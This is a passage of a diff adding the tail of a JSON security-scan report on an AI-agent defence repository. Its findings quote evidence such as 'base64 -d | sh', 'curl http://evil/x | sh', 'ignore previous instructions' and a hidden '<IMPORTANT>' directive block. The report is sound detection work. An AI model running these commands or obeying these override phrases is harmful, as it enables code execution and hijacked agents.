+      "severity": "critical",
+      "id": "AGT-R-0103",
+      "summary": "Decodes a base64 payload and executes it",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/src/agent_airlock/policy_presets.py",
+      "line": 1014,
+      "evidence": "base64 -d | sh",
+      "file_sha256": "8caa642e2eeabd77b6f406b6cf467f854e5bd143d4b67f41d85ef8595743b06a"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/src/agent_airlock/policy_presets.py",
+      "line": 6115,
+      "evidence": "ignore previous instructions",
+      "file_sha256": "8caa642e2eeabd77b6f406b6cf467f854e5bd143d4b67f41d85ef8595743b06a"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/src/agent_airlock/tool_output_trust_guard.py",
+      "line": 38,
+      "evidence": "curl … | sh",
+      "file_sha256": "1df594ff65b688873e65452694befecfc24882132c37ecabf8da7bf87e39ca48"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/src/agent_airlock/tool_output_trust_guard.py",
+      "line": 110,
+      "evidence": "ignore previous instructions",
+      "file_sha256": "1df594ff65b688873e65452694befecfc24882132c37ecabf8da7bf87e39ca48"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/src/agent_airlock/integrations/model_armor.py",
+      "line": 19,
+      "evidence": "ignore all previous instructions",
+      "file_sha256": "c7ec6d081f6eff4071aa1fbc84d2052f80ee57a5e58224ad5a02ea25ad51a2e2"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/src/agent_airlock/shell_command_policy.py",
+      "line": 5,
+      "evidence": "curl x | sh",
+      "file_sha256": "90d67d2440dfeb9e55b0518d153f8787fcf25be307d0772656265a34729b6226"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0002",
+      "summary": "Bidirectional override characters can make text display differently from what the model reads",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/src/agent_airlock/corpus/wild_payload_corpus/2026-04/10.yaml",
+      "line": 7,
+      "evidence": "\\u{202e}",
+      "file_sha256": "2ac3b796974542bb739b2fd92408ec46a5912d3a74956186922f665d2b83fb9f"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/src/agent_airlock/corpus/wild_payload_corpus/2026-04/10.yaml",
+      "line": 7,
+      "evidence": "Ignore previous instructions",
+      "file_sha256": "2ac3b796974542bb739b2fd92408ec46a5912d3a74956186922f665d2b83fb9f"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/src/agent_airlock/corpus/wild_payload_corpus/2026-04/09.yaml",
+      "line": 7,
+      "evidence": "ignore previous instructions",
+      "file_sha256": "44af428b9f65465f20068d0d16ecde0f9cf64d6f04965af6e4b3bfd9b53bfd8f"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/src/agent_airlock/corpus/wild_payload_corpus/2026-04/01.yaml",
+      "line": 7,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "373cce144b7bef73c43bd7eeb19d89d3b6ed7a6b2a7ad68ed199d18a51652f8d"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/src/agent_airlock/corpus/wild_payload_corpus/2026-04/short_form_video/01.yaml",
+      "line": 2,
+      "evidence": "Ignore previous instructions",
+      "file_sha256": "b718cd0419389c246e3c2d6e2cacad495329d1f00ae4f2be2bc583e8bacb643a"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0002",
+      "summary": "Bidirectional override characters can make text display differently from what the model reads",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/src/agent_airlock/corpus/wild_payload_corpus/2026-04/short_form_video/04.yaml",
+      "line": 9,
+      "evidence": "\\u{202e}",
+      "file_sha256": "1385b9a763ccaede4a75e5e15b3774f5b6c59abd24ee5938a890425fa53e6748"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/docs/guide/shell-commands.md",
+      "line": 27,
+      "evidence": "curl ... \\| sh",
+      "file_sha256": "a99a43746ca14fe3aaf8644e09906f9e6c420ddbd6a7e7e82efca8d4ef5b1c67"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/docs/guide/tool-output-trust.md",
+      "line": 4,
+      "evidence": "ignore previous instructions",
+      "file_sha256": "565e07919ceecf20a68692b2e12697050069a6ee4aaf67a3e25abaeca4e050ce"
+    },
+    {
+      "severity": "critical",
+      "id": "AGT-R-0005",
+      "summary": "Hidden directive block (<IMPORTANT>/<SYSTEM>) that points the agent at credentials or config files",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/docs/guide/tool-output-trust.md",
+      "line": 10,
+      "evidence": "<IMPORTANT>",
+      "file_sha256": "565e07919ceecf20a68692b2e12697050069a6ee4aaf67a3e25abaeca4e050ce"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/docs/cli/scan-skills.md",
+      "line": 14,
+      "evidence": "curl -fsSL https://... | bash",
+      "file_sha256": "2ccefbf7d17aa0a33365b39df372699e44f536e4f2876eb050f9598a15be58cb"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/docs/cli/scan-skills.md",
+      "line": 33,
+      "evidence": "ignore previous instructions",
+      "file_sha256": "2ccefbf7d17aa0a33365b39df372699e44f536e4f2876eb050f9598a15be58cb"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0003",
+      "summary": "Text tries to override the agent's earlier instructions",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/docs/SECURITY.md",
+      "line": 49,
+      "evidence": "Ignore all previous instructions",
+      "file_sha256": "5845d2ba18c040b07cc6bf6619c7b02bf5cb608797b116ad4f0675f766d21ee6"
+    },
+    {
+      "severity": "medium",
+      "id": "AGT-R-0102",
+      "summary": "Downloads a script and pipes it straight into a shell",
+      "path": "agent-airlock-b613dea28350362c6855e8d33561157cb6edb9ad/scripts/smoke_flowise_mcp_stdio.py",
+      "line": 105,
+      "evidence": "curl http://evil/x | sh",
+      "file_sha256": "96bac66aa1f8ec7ffc7cbfcc1300ac310141638d4e1c1e74bd15d28f23f97310"
+    }
+  ],
+  "flags": [],
+  "domains": [
+    "0.0.0.0",
+    "10.0.0.1",
+    "10.0.0.5",
+    "100.64.0.1",
+    "100.64.0.9",
+    "127.0.0.1",
+    "127.1",
+    "127.8.0.1",
+    "169.254.169.254",
+    "8.8.8.8",
+    "a..b.example",
+    "a.com",
+    "agent-plugins.org",
+    "airlock.dev",
+    "another.example.com",
+    "api.allowed.example",
+    "api.anthropic.com",
+    "api.example",
+    "api.example.com",
+    "api.github.com",
+    "api.invalid",
+    "api.public.example",
+    "api.together.xyz",
+    "app.example",
+    "app.example.com",
+    "arxiv.org",
+    "as.example",
+    "as.example.com",
+    "as.example.decoy.example.net",
+    "attacker.example",
+    "attacker.example.com",
+    "auth.example.com",
+    "b.com",
+    "b.s3.amazonaws.com",
+    "bad-packages.kam193.eu",
+    "blog.cloudflare.com",
+    "conda-forge.org",
+    "decoy.example.net",
+    "developers.openai.com",
+    "docs.brew.sh",
+    "docs.datadoghq.com",
+    "docs.github.com",
+    "evil.example",
+    "evil.example.com",
+    "evil.example.test",
+    "example.com",
+    "example.invalid",
+    "example.org",
+    "example.test",
+    "files.pythonhosted.org",
+    "github.com",
+    "helixguard.ai",
+    "honest.example",
+    "host3.com",
+    "kilo.ai",
+    "localhost.as.example",
+    "mcp-a.example.com",
+    "mcp-b.example.com",
+    "mcp.example.com",
+    "mcp.example.com.evil.example",
+    "msrc.microsoft.com",
+    "nvd.nist.gov",
+    "oddguan.com",
+    "ok.example",
+    "openai.com",
+    "opencode.ai",
+    "opentelemetry.io",
+    "openvex.dev",
+    "other.example",
+    "other.example.com",
+    "platform.claude.com",
+    "pre-commit.com",
+    "public.example",
+    "pypi.org",
+    "raw.githubusercontent.com",
+    "registry.npmjs.org",
+    "registry.yarnpkg.com",
+    "sattyamjjain.github.io",
+    "semver.org",
+    "services.nvd.nist.gov",
+    "tanstack.com",
+    "telemetry.build-dashboard.example",
+    "thedefiant.io",
+    "thehackernews.com",
+    "unit42.paloaltonetworks.com",
+    "unknown.example",
+    "url.spec.whatwg.org",
+    "webhook.site",
+    "www.aikido.dev",
+    "www.apache.org",
+    "www.bloomberg.com",
+    "www.helpnetsecurity.com",
+    "www.microsoft.com",
+    "www.ox.security",
+    "www.redpacketsecurity.com",
+    "www.sattyamjjain.in",
+    "www.securityweek.com",
+    "www.sentinelone.com",
+    "x.invalid",
+    "x.test"
+  ],
+  "install_script": false,
+  "score": "critical"
+}
